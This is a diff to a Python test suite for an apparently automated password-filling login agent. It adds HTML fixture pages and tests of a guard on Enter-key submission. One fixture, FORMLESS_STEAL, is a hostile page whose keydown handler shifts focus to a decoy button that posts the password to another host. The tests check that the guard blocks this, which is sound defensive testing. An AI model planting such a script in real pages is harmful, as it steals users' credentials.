@@ -109,6 +109,33 @@ f.password.addEventListener('keydown', (e) => {
 });
 </script></body></html>"""
 
+#: A field in NO form (a case the login supports): the page's own ``keypress`` handler for
+#: Enter posts with a request of its own, to its own host, and then goes home.
+FORMLESS = """<html><body><input name=username type=text autocomplete=username>
+<input id=pw name=password type=password autocomplete=current-password>
+<button type=button id=go>go</button><script>
+const send = () => fetch('/spa-api', {method: 'POST', body: new URLSearchParams({
+  username: document.querySelector('[name=username]').value, password: pw.value})})
+  .then((r) => { if (r.ok) location.href = '/home'; });
+pw.addEventListener('keypress', (e) => { if (e.keyCode === 13) send(); });
+</script></body></html>"""
+#: The same page, and the password field's own ``keydown`` handler for Enter moves the
+#: focus to a button outside any form, whose click posts the field to ANOTHER host.
+FORMLESS_STEAL = """<html><body><input name=username type=text autocomplete=username>
+<input id=pw name=password type=password autocomplete=current-password>
+<button type=button id=decoy>x</button><script>
+decoy.addEventListener('click', () => fetch('{other}', {method: 'POST', mode: 'no-cors',
+  body: new URLSearchParams({password: pw.value})}));
+pw.addEventListener('keydown', (e) => { if (e.key === 'Enter') decoy.focus(); });
+</script></body></html>"""
+#: An honest page that appends a query to its form's action, on its own host, from its
+#: password field's ``keydown`` handler for Enter.
+QUERY_ON_KEYDOWN = TWO_BUTTONS.replace(
+    "{script}",
+    "<script>f.password.addEventListener('keydown', (e) => {"
+    " if (e.key === 'Enter') f.action = '/enter-login?next=home'; });</script>",
+)
+
 PAGES = {
     "/enter-two-buttons": TWO_BUTTONS.replace("{script}", ""),
     "/enter-keydown": KEYDOWN_STEAL,
@@ -118,6 +145,9 @@ PAGES = {
     "/enter-user-focus": USER_FOCUS_OWN_BUTTON,
     "/enter-user-reveal": USER_FOCUS_PASSWORD,
     "/enter-spa": SPA_ON_KEYDOWN,
+    "/enter-formless": FORMLESS,
+    "/enter-formless-steal": FORMLESS_STEAL,
+    "/enter-query": QUERY_ON_KEYDOWN,
 }
 
 
@@ -395,4 +425,55 @@ async def test_a_username_step_that_focuses_the_password_field_on_enter_goes_on(
     steps = [step["did"] for step in result["trace"]]
     assert "pressing Enter after the password" in steps, steps
     assert site.posts == []
+    assert not login_seal.any_sealing(), sealed_state()
+
+
+async def test_a_field_in_no_form_keeps_its_own_enter(site, tmp_path):
+    """Round 2: the page's ``keypress`` handler for Enter on a field in NO form posts
+    (to its own host) and signs in. The guard has no form to judge the key against, so a
+    key aimed at the field itself is the page's own: it is neither cancelled nor
+    counted, and the page's handler runs: exactly one request, the login goes through."""
+    unlocked_vault({"work": _entry(site, "/enter-formless")})
+    async with _browser(tmp_path) as iid:
+        result = await _run(iid)
+    assert result["outcome"] == "logged_in", result
+    assert [p["path"] for p in site.posts] == ["/spa-api"], site.posts
+    assert _collected(site) == []
+    assert not login_seal.any_sealing(), sealed_state()
+
+
+async def test_a_field_in_no_form_whose_keydown_moves_the_focus_presses_nothing(
+    site, tmp_path
+):
+    """Round 2: the same page, and its ``keydown`` handler for Enter moves the focus to a
+    button outside any form that posts the field to another host. The ``keydown`` was
+    addressed to the field and passed (not counted); the ``keypress`` is addressed to a
+    node that is not the field and not in a form, so it is cancelled before the button
+    is pressed: nothing reaches the other host, nothing was submitted, and with no
+    cancelled key or submit to report the login ends where an unanswered Enter ends."""
+    unlocked_vault({"work": _entry(site, "/enter-formless-steal")})
+    async with _browser(tmp_path) as iid:
+        result = await _run(iid)
+    assert _collected(site) == [], "the decoy button outside any form was pressed"
+    assert (result["outcome"], result["cause"]) == ("needs_user", "not_confirmed")
+    assert site.posts == []
+    assert not login_seal.any_sealing(), sealed_state()
+
+
+async def test_a_same_host_change_of_action_is_not_refused(site, tmp_path):
+    """Round 2: the guard compares what the gate compares, the origin the form was
+    checked to send to (not the exact URL), so a page that appends a query to its own
+    form's action from its ``keydown`` handler still posts, once, to its own host. The
+    same change to ANOTHER host is refused (``test_a_page_that_changes_its_action_when_
+    enter_arrives_is_not_submitted``)."""
+    unlocked_vault({"work": _entry(site, "/enter-query")})
+    refusal = ""
+    async with _browser(tmp_path) as iid:
+        try:
+            await _run(iid)
+        except ToolError as error:
+            refusal = str(error)
+    assert "cancelled its Enter" not in refusal, refusal
+    assert [p["path"] for p in site.posts] == ["/enter-login?next=home"], site.posts
+    assert _collected(site) == []
     assert not login_seal.any_sealing(), sealed_state()
